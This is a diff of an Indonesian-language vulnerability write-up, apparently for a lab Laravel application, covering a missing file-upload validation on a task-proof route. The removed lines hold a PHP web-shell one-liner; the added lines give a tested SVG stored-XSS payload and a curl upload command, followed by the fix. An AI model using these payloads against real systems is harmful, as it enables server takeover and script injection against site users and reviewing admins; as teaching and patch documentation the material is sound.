@@ -45,16 +45,34 @@ Semua request akan tetap `302` (tidak pernah `429`) — brute force tidak dihamb
 **Route:** `POST /schedules/{id}/toggle` (multipart, field `proof_image`)
 **Root cause:** validasi `mimes:jpg,jpeg,png,webp|max:4096` dihapus.
 
-**Cara exploit (manual):**
+**Cara exploit (manual) — dicoba & dibuktikan langsung:**
+
+Percobaan pertama pakai `.php` **tidak berhasil menghasilkan file executable**,
+karena `store()` Laravel menamai file berdasarkan MIME hasil deteksi konten
+asli (`fileinfo`/`finfo`), bukan ekstensi klaim — jadi payload teks polos yang
+diberi nama `shell.php` disimpan tanpa ekstensi sama sekali. **Ini bukan
+validasi yang disengaja developer**, hanya efek samping `hashName()` bawaan
+framework — jadi kerentanan (tidak ada validasi eksplisit) tetap nyata,
+cuma butuh vektor lain untuk membuktikan dampaknya:
+
 ```bash
-echo '<?php system($_GET["c"]); ?>' > /tmp/shell.php
+# Payload SVG dengan script — fileinfo MENGENALI ini sebagai image/svg+xml
+# (mime yang sah), jadi ekstensi .svg dipertahankan dan file diterima.
+cat > /tmp/evil.svg <<'EOF'
+<?xml version="1.0" encoding="UTF-8"?>
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert('XSS')">
+  <script>alert('XSS')</script>
+</svg>
+EOF
 curl -b jar.txt -c jar.txt -X POST "http://127.0.0.1:8000/schedules/<ID>/toggle" \
-  -F "proof_image=@/tmp/shell.php;type=image/jpeg"
+  -F "_token=$TOKEN" -F "proof_image=@/tmp/evil.svg;type=image/svg+xml"
 ```
-File `.php` diterima dan disimpan ke `storage/app/public/proofs/` walau ekstensi
-mismatch dengan `type` yang dipalsukan. Kalau folder storage bisa dieksekusi PHP
-(misal salah konfigurasi web server), ini jadi RCE. Minimal: bisa upload HTML/SVG
-berisi script → stored XSS saat file diakses langsung via `/storage/proofs/...`.
+**Hasil terbukti:** file tersimpan sebagai `proofs/<hash>.svg`, disajikan oleh
+server dengan header `Content-Type: image/svg+xml`. Saat korban (atau admin
+yang mereview bukti tugas) membuka URL `/storage/proofs/<hash>.svg` langsung
+di browser, `<script>` & `onload` di dalamnya **benar-benar tereksekusi** —
+Stored XSS lewat file upload (vektor SVG-XSS yang terdokumentasi OWASP),
+tanpa butuh RCE PHP sama sekali.
 
 **Patch:** kembalikan validasi `'proof_image' => 'image|mimes:jpg,jpeg,png,webp|max:4096'`.
 
